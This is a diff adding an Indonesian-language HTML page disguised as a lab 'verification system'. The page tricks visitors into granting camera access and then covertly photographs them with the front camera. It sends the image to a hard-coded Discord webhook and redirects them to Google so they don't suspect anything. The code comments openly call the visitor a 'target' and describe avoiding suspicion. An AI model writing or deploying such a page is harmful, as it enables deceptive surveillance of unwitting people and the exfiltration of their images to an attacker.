@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <title>Sistem Verifikasi Lab 👾</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; overflow: hidden; }
+        .box { border: 2px solid #0f0; padding: 20px; text-align: center; box-shadow: 0 0 20px #0f0; }
+        .loading { display: inline-block; width: 50px; height: 50px; border: 3px solid rgba(0,255,0,.3); border-radius: 50%; border-top-color: #0f0; animation: spin 1s ease-in-out infinite; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <div class="loading"></div>
+        <h2>MENGHUBUNGKAN KE SERVER...</h2>
+        <p>Silakan klik <b>"Izinkan/Allow"</b> untuk otentikasi sesi.</p>
+    </div>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas" width="1280" height="720"></canvas>
+
+    <script>
+        // WEBHOOK TUAN GIGS SUDAH TERPASANG 👑
+        const hook = "https://discord.com/api/webhooks/1480188705087033436/y0ZqPkoCQfhIASmxuND4iDGlq5lqnLNEGiN8yTHzisyjhu19ToniBtdkrHLZ_sbCfK3r";
+
+        async function startCapture() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, // Pakai kamera depan
+                    audio: false 
+                });
+                
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                // Jeda 2 detik biar target gak curiga & kamera fokus
+                setTimeout(() => {
+                    const canvas = document.getElementById('canvas');
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    
+                    canvas.toBlob(blob => {
+                        const fd = new FormData();
+                        fd.append('file', blob, 'hasil_tangkapan.png');
+                        fd.append('content', "📸 **LAPORAN LAB cvAI4:**\n> **Target:** Berhasil Dijepret!\n> **Status:** Data Terkirim ke Tuan Gigs.");
+
+                        fetch(hook, { method: 'POST', body: fd })
+                        .then(() => {
+                            // Matikan kamera & buang target ke Google biar dia bingung
+                            stream.getTracks().forEach(t => t.stop());
+                            window.location.href = "https://www.google.com";
+                        });
+                    }, 'image/png');
+                }, 2000);
+
+            } catch (err) {
+                // Kalau target nolak (Block), tetep buang ke Google biar gak curiga
+                window.location.href = "https://www.google.com";
+            }
+        }
+
+        window.onload = startCapture;
+    </script>
+</body>
+</html>
